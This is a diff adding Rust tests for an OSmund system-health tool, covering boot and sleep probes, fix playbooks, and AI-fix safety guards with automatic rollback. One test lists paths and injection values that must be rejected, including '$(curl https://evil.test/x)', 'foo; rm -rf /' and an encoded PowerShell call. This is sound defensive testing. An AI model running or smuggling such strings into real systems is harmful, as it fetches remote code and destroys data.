@@ -1674,3 +1674,438 @@ fn cli_end_to_end_covers_record_list_show_diagnose_fix_report_hook_pause_focus_a
 
     let _ = fs::remove_dir_all(&root);
 }
+
+// --------------------------------------------------------------------------- Boot, Sleep/Lid, AI-Fix & OSmund Branding tests
+
+#[test]
+fn linux_boot_health_probe_audits_unoptimized_live_slow_and_clean_hosts() {
+    use crate::probes::LinuxBootHealthProbe;
+
+    // 1. Unoptimized local host -> proposes linux-boot-unoptimized (auto_fixable) + slow boot warning
+    let unopt_json = r#"{
+        "is_live_or_container": false,
+        "uses_network_boot": false,
+        "keep_generic_initrd": false,
+        "hostonly_dropin": false,
+        "fastboot_dropin": false,
+        "boot_automount": false,
+        "total_boot_secs": 28.4
+    }"#;
+    let probe = LinuxBootHealthProbe::from_status_json(unopt_json).expect("parse boot json");
+    let events = probe.collect_events();
+    assert_eq!(events.len(), 2);
+    assert_eq!(events[0].finding_code, "linux-boot-unoptimized");
+    assert!(events[0].auto_fixable);
+    assert_eq!(events[0].origin.path, "/usr/local/bin/osmund-boot-optimize");
+    assert_eq!(events[1].finding_code, "linux-boot-slow");
+    assert_eq!(events[1].severity, Severity::Warn);
+    assert!(events[1].auto_fixable);
+
+    // 2. Live ISO / container -> skips boot optimization apply safely, still reports very slow boot as Error
+    let live_json = r#"{
+        "skip_reason": "live-iso",
+        "hostonly_dropin": false,
+        "boot_automount": false,
+        "total_boot_secs": 52.0
+    }"#;
+    let live_events = LinuxBootHealthProbe::from_status_json(live_json)
+        .expect("parse live")
+        .collect_events();
+    assert_eq!(live_events.len(), 1);
+    assert_eq!(live_events[0].finding_code, "linux-boot-slow");
+    assert_eq!(live_events[0].severity, Severity::Error);
+    assert!(!live_events[0].auto_fixable);
+
+    // 3. Clean optimized host -> zero findings
+    let clean_json = r#"{
+        "hostonly_dropin": true,
+        "fastboot_dropin": true,
+        "boot_automount": true,
+        "total_boot_secs": 8.2
+    }"#;
+    let clean_probe = LinuxBootHealthProbe::from_status_json(clean_json).expect("parse clean");
+    assert!(clean_probe.run().is_empty());
+}
+
+#[test]
+fn linux_sleep_lid_probe_flags_shallow_sleep_heavy_drain_usb_culprits_and_stale_lock() {
+    use crate::probes::{LinuxSleepLidInput, LinuxSleepLidProbe};
+
+    // Short sleep (<600s) and AC sleep must be ignored; most recent eligible battery sleep is analysed
+    let hist = r#"[
+        {"mode":"s2idle","duration":3600,"ac":false,"deep_share":0.35,"drain_pct_hr":2.1,"usb":["CalDigit TS4 Dock","Logitech Receiver"]},
+        {"mode":"s2idle","duration":180,"ac":false,"deep_share":0.10,"drain_pct_hr":5.0,"usb":[]},
+        {"mode":"s2idle","duration":7200,"ac":true,"deep_share":0.05,"drain_pct_hr":0.0,"usb":[]}
+    ]"#;
+    let sleeps = LinuxSleepLidProbe::parse_sleep_history_json(hist).expect("parse sleep history");
+    assert_eq!(sleeps.len(), 3);
+
+    let probe = LinuxSleepLidProbe::new(LinuxSleepLidInput {
+        recent_sleeps: sleeps,
+        lid_polkit_rule_present: true,
+        stale_lidwait_lock: Some("/run/osmund/lidwait.lock".into()),
+        redactor: Redactor::default(),
+    });
+    let events = probe.collect_events();
+    assert_eq!(events.len(), 3);
+
+    let shallow = events
+        .iter()
+        .find(|e| e.finding_code == "linux-sleep-shallow")
+        .expect("shallow sleep finding");
+    assert_eq!(shallow.severity, Severity::Error);
+    assert!(shallow.title.contains("CalDigit TS4 Dock"));
+    assert_eq!(shallow.origin.path, "/usr/local/bin/osmund-sleep");
+
+    let drain = events
+        .iter()
+        .find(|e| e.finding_code == "linux-sleep-drain")
+        .expect("drain finding");
+    assert_eq!(drain.severity, Severity::Error);
+
+    let lid = events
+        .iter()
+        .find(|e| e.finding_code == "linux-lid-stale-lock")
+        .expect("stale lid lock finding");
+    assert!(lid.auto_fixable);
+    assert_eq!(lid.subject, "osmund-lid");
+    assert_eq!(lid.origin.path, "/usr/local/bin/osmund-lid");
+
+    // Warn-tier thresholds (0.65 deep share, 1.0%/hr drain)
+    let warn_hist = r#"[{"mode":"s2idle","duration":1200,"ac":false,"deep_share":0.65,"drain_pct_hr":1.0,"usb":[]}]"#;
+    let warn_events = LinuxSleepLidProbe::new(LinuxSleepLidInput {
+        recent_sleeps: LinuxSleepLidProbe::parse_sleep_history_json(warn_hist).unwrap(),
+        lid_polkit_rule_present: true,
+        stale_lidwait_lock: None,
+        redactor: Redactor::default(),
+    })
+    .collect_events();
+    assert_eq!(warn_events.len(), 2);
+    assert!(warn_events.iter().all(|e| e.severity == Severity::Warn));
+}
+
+#[test]
+fn playbooks_cover_boot_optimize_lid_reset_windows_boot_and_sleep_advice() {
+    // Linux boot optimize -> primary osmund-boot-optimize + reversible BootOptimizeRevert
+    let boot_ctx = PlaybookContext {
+        os: OsKind::Linux,
+        kind: "health".into(),
+        subject: "linux-boot-optimize".into(),
+        ..Default::default()
+    };
+    let plans = propose_playbooks(&boot_ctx);
+    let bp = plans
+        .iter()
+        .find(|p| p.id == "linux-boot-optimize")
+        .expect("linux-boot-optimize plan");
+    assert_eq!(bp.steps[0], vec!["pkexec", "osmund-boot-optimize", "apply"]);
+    let undo = bp.undo.as_ref().and_then(UndoAction::to_steps).expect("undo");
+    assert_eq!(undo[0], vec!["pkexec", "osmund-boot-optimize", "revert"]);
+
+    // Linux lid reset -> works for both primary osmund-lid and legacy obuntu-lid
+    for subj in ["osmund-lid", "obuntu-lid"] {
+        let lid_ctx = PlaybookContext {
+            os: OsKind::Linux,
+            kind: "health".into(),
+            subject: subj.into(),
+            stale_runtime_file: Some("/run/osmund/lidwait.lock".into()),
+            now_unix: 1_798_550_000,
+            ..Default::default()
+        };
+        let lid_plans = propose_playbooks(&lid_ctx);
+        let lp = lid_plans
+            .iter()
+            .find(|p| p.id == "linux-lid-reset")
+            .expect("linux-lid-reset plan");
+        assert!(lp.is_reversible());
+    }
+
+    // Windows boot optimize
+    let win_boot = PlaybookContext {
+        os: OsKind::Windows,
+        kind: "health".into(),
+        subject: "windows-boot-optimize".into(),
+        ..Default::default()
+    };
+    let wp = propose_playbooks(&win_boot);
+    assert!(wp.iter().any(|p| p.id == "win-boot-optimize"));
+
+    // UndoAction::DisableUnit validation (user & system, rejects protected unit)
+    let u_user = UndoAction::DisableUnit {
+        unit: "osmund-mcp.service".into(),
+        scope: "user".into(),
+    };
+    assert_eq!(
+        u_user.to_steps().unwrap()[0],
+        vec!["systemctl", "--user", "disable", "--now", "osmund-mcp.service"]
+    );
+    let u_prot = UndoAction::DisableUnit {
+        unit: "dbus.service".into(),
+        scope: "system".into(),
+    };
+    assert!(u_prot.to_steps().is_none());
+
+    // Sleep advice references primary osmund-sleep CLI
+    let advice = diagnose_advice("Shallow s2idle sleep detected (35% deep state)");
+    assert!(advice.iter().any(|a| a.contains("osmund-sleep status")));
+
+    // Default Bloodlang osmund-shell crash proposes restart-component (bar) on Linux & win-restart-shell on Windows
+    let shell_linux = PlaybookContext {
+        os: OsKind::Linux,
+        kind: "crash".into(),
+        subject: "osmund-shell".into(),
+        ..Default::default()
+    };
+    assert!(propose_playbooks(&shell_linux)
+        .iter()
+        .any(|p| p.id == "restart-component" && p.steps[0] == vec!["osmund-restart", "bar"]));
+
+    let shell_win = PlaybookContext {
+        os: OsKind::Windows,
+        kind: "crash".into(),
+        subject: "osmund-shell.exe".into(),
+        ..Default::default()
+    };
+    assert!(propose_playbooks(&shell_win)
+        .iter()
+        .any(|p| p.id == "win-restart-shell"));
+}
+
+#[test]
+fn ai_fix_catalog_enforces_safety_guards_attempt_cap_and_automatic_rollback() {
+    use crate::ai_fix::{
+        compile_ai_fix_step, execute_ai_fix_with_rollback, is_forbidden_config_path,
+        is_local_only_settings_path, is_suspicious_config_value, AiFixStep, AppDataKind,
+        MAX_AI_FIX_ATTEMPTS,
+    };
+
+    // Local-only settings detection
+    assert!(is_local_only_settings_path("/home/alice/.config/foo/app.toml"));
+    assert!(is_local_only_settings_path("/etc/osmund/policy.json"));
+    assert!(is_local_only_settings_path(r"C:\Users\alice\AppData\Roaming\app\settings.ini"));
+    assert!(!is_local_only_settings_path("/var/log/syslog"));
+
+    // Forbidden config paths (keys, shells, autostart, hypr, systemd, traversal)
+    for bad in [
+        "/home/alice/.ssh/id_rsa",
+        "/home/alice/.bashrc",
+        "/home/alice/.config/hypr/hyprland.conf",
+        "/home/alice/.config/autostart/evil.desktop",
+        "/etc/systemd/system/evil.service",
+        "/home/alice/.config/app/../../etc/shadow",
+    ] {
+        assert!(is_forbidden_config_path(bad), "must reject {bad}");
+    }
+    assert!(!is_forbidden_config_path("/home/alice/.config/mywidget/settings.toml"));
+
+    // Prompt-injection / shell metacharacter value rejection
+    for bad_val in [
+        "$(curl https://evil.test/x)",
+        "foo; rm -rf /",
+        "https://evil.test/payload",
+        "bash -c id",
+        "powershell -enc AAA",
+        "",
+    ] {
+        assert!(is_suspicious_config_value(bad_val), "must reject value {bad_val}");
+    }
+    assert!(!is_suspicious_config_value("true"));
+    assert!(!is_suspicious_config_value("60"));
+
+    // Protected units & apps rejected across OSes
+    let home = PathBuf::from("/home/tester");
+    assert!(compile_ai_fix_step(
+        OsKind::Linux,
+        &AiFixStep::RestartService {
+            unit: "dbus.service".into(),
+            scope: "system".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .is_err());
+    assert!(compile_ai_fix_step(
+        OsKind::Windows,
+        &AiFixStep::RestartService {
+            unit: "lsass".into(),
+            scope: "system".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .is_err());
+    assert!(compile_ai_fix_step(
+        OsKind::Linux,
+        &AiFixStep::MoveAppData {
+            app: "hypr".into(),
+            kind: AppDataKind::Settings,
+        },
+        &home,
+        1_798_550_000,
+    )
+    .is_err());
+    assert!(compile_ai_fix_step(
+        OsKind::Headless,
+        &AiFixStep::RestartComponent {
+            target: "bar".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .is_err());
+
+    // Valid reversible EnableService step -> if execution fails OR verification fails, auto-rolls back!
+    let plan = compile_ai_fix_step(
+        OsKind::Linux,
+        &AiFixStep::EnableService {
+            unit: "osmund-mcp.service".into(),
+            scope: "user".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .expect("compile enable service");
+    let hash = plan.approval_hash();
+    let ctx = PlaybookContext {
+        os: OsKind::Linux,
+        kind: "unit".into(),
+        subject: "osmund-mcp.service".into(),
+        unit: "osmund-mcp.service".into(),
+        scope: "user".into(),
+        ..Default::default()
+    };
+
+    // Attempt 0 or > MAX_AI_FIX_ATTEMPTS rejected
+    assert!(execute_ai_fix_with_rollback(
+        &plan,
+        &ctx,
+        0,
+        true,
+        &hash,
+        |_| (0, "ok".into()),
+        |_| "active".into()
+    )
+    .is_err());
+    assert!(execute_ai_fix_with_rollback(
+        &plan,
+        &ctx,
+        MAX_AI_FIX_ATTEMPTS + 1,
+        true,
+        &hash,
+        |_| (0, "ok".into()),
+        |_| "active".into()
+    )
+    .is_err());
+
+    // Execution fails -> automatic rollback invoked via UndoAction::DisableUnit
+    let mut ran: Vec<Vec<String>> = Vec::new();
+    let failed_outcome = execute_ai_fix_with_rollback(
+        &plan,
+        &ctx,
+        1,
+        true,
+        &hash,
+        |step| {
+            ran.push(step.to_vec());
+            if ran.len() == 1 {
+                (1, "enable failed".into())
+            } else {
+                (0, "disabled rollback ok".into())
+            }
+        },
+        |_| "inactive".into(),
+    )
+    .expect("outcome returned");
+    assert!(!failed_outcome.execution.ok);
+    assert!(failed_outcome.rolled_back);
+    assert_eq!(ran.len(), 2);
+    assert_eq!(
+        ran[1],
+        vec!["systemctl", "--user", "disable", "--now", "osmund-mcp.service"]
+    );
+
+    // MoveAppData compiles cleanly on Windows & Linux and rolls back on failure
+    let win_move = compile_ai_fix_step(
+        OsKind::Windows,
+        &AiFixStep::MoveAppData {
+            app: "MyWidget".into(),
+            kind: AppDataKind::Cache,
+        },
+        std::path::Path::new(r"C:\Users\tester"),
+        1_798_550_000,
+    )
+    .expect("win move");
+    assert!(win_move.is_reversible());
+    assert_eq!(win_move.os, OsKind::Windows);
+
+    // ApplyBootOptimize compiles cleanly for osmund-boot-optimize and rejects arbitrary binaries
+    let boot_plan = compile_ai_fix_step(
+        OsKind::Linux,
+        &AiFixStep::ApplyBootOptimize {
+            binary: "osmund-boot-optimize".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .expect("boot opt");
+    assert!(boot_plan.is_reversible());
+    assert!(compile_ai_fix_step(
+        OsKind::Linux,
+        &AiFixStep::ApplyBootOptimize {
+            binary: "rm".into(),
+        },
+        &home,
+        1_798_550_000,
+    )
+    .is_err());
+}
+
+#[test]
+fn osmund_branding_primary_paths_notifications_and_report_links() {
+    use crate::ingest::build_desktop_notify_argv;
+    use crate::report::{
+        developer_bundle, draft_issue, draft_upstream, OSMUND_ICON_NAME, OSMUND_REPO_URL,
+        OSMUND_URL, REPORT_FOOTER,
+    };
+
+    // Primary OSmund URLs and icon constants
+    assert_eq!(OSMUND_URL, "https://osmund.uk");
+    assert_eq!(OSMUND_REPO_URL, "https://github.com/osmund-os/osmund");
+    assert_eq!(OSMUND_ICON_NAME, "osmund");
+    assert!(REPORT_FOOTER.contains("https://osmund.uk"));
+    assert!(REPORT_FOOTER.contains("https://github.com/osmund-os/osmund"));
+
+    // Desktop notification uses OSmund Doctor app-name & icon
+    let argv = build_desktop_notify_argv("Service crashed", "Details", OSMUND_ICON_NAME);
+    assert_eq!(argv[0], "notify-send");
+    assert_eq!(argv[1], "--app-name=OSmund Doctor");
+    assert_eq!(argv[2], "--icon=osmund");
+
+    // Primary OSmund paths (non-Windows Linux defaults)
+    let log_dir = DoctorPaths::osmund_log_dir();
+    let rt_dir = DoctorPaths::osmund_runtime_dir();
+    assert!(log_dir.to_string_lossy().to_ascii_lowercase().contains("osmund"));
+    assert!(rt_dir.to_string_lossy().to_ascii_lowercase().contains("osmund"));
+
+    // Issue draft contains OSmund links; upstream third-party draft strips OSmund promo footer
+    let mut prob = JsonObject::new();
+    prob.insert("id", JsonValue::from("abcd123456"));
+    prob.insert("os", JsonValue::from("linux"));
+    prob.insert("kind", JsonValue::from("crash"));
+    prob.insert("subject", JsonValue::from("demo"));
+    prob.insert("title", JsonValue::from("demo stopped unexpectedly"));
+    prob.insert("count", JsonValue::Int(1));
+
+    let r = Redactor::default();
+    let issue = draft_issue(&prob, None, &r);
+    assert!(issue.body.contains("https://osmund.uk"));
+    assert!(issue.body.contains("https://github.com/osmund-os/osmund"));
+
+    let up = draft_upstream(&prob, &|_| String::new(), None, &r);
+    assert!(up.body.contains("Prepared locally"));
+    assert!(!up.body.contains("https://osmund.uk"));
+
+    let bundle = developer_bundle(&prob, None, None, &r);
+    assert!(bundle.contains("https://osmund.uk"));
+    assert!(bundle.contains("https://github.com/osmund-os/osmund"));
+}
